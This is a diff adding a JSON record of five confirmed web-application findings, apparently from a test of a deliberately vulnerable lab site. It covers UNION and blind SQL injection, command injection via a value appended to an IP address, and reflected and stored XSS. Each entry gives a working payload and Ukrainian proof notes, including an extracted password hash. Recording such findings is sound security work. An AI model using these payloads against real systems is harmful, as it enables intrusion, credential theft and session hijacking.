@@ -1,0 +1,42 @@
+[
+  {
+    "id": "SQLI",
+    "name": "SQL Injection (UNION)",
+    "cwe": "CWE-89",
+    "payload": "id=' UNION SELECT user, password FROM users -- -",
+    "proof": "Витягнуто 5 MD5-хешів паролів, напр. admin→5f4dcc3b5aa765d61d8327deb882cf99",
+    "confirmed": true
+  },
+  {
+    "id": "SQLI_BLIND",
+    "name": "Blind SQL Injection (boolean-based)",
+    "cwe": "CWE-89",
+    "payload": "id=1' AND '1'='1  vs  id=1' AND '1'='2",
+    "proof": "TRUE→'exists' (200), FALSE→'MISSING' (404): булева відмінність підтверджує сліпу ін'єкцію",
+    "confirmed": true
+  },
+  {
+    "id": "CMDI",
+    "name": "OS Command Injection",
+    "cwe": "CWE-78",
+    "payload": "ip=127.0.0.1 & whoami",
+    "proof": "Після виводу ping виконано whoami → desktop-lab\\user",
+    "confirmed": true
+  },
+  {
+    "id": "XSS_R",
+    "name": "Reflected XSS",
+    "cwe": "CWE-79",
+    "payload": "name=<script>alert(document.cookie)</script>",
+    "proof": "Рядок <script>…</script> повернуто у HTML дослівно (без htmlspecialchars)",
+    "confirmed": true
+  },
+  {
+    "id": "XSS_S",
+    "name": "Stored XSS (guestbook)",
+    "cwe": "CWE-79",
+    "payload": "mtxMessage=<script>alert('stored-xss')</script>",
+    "proof": "Скрипт збережено в БД і повернуто в HTML як поточній, так і новій сесії",
+    "confirmed": true
+  }
+]
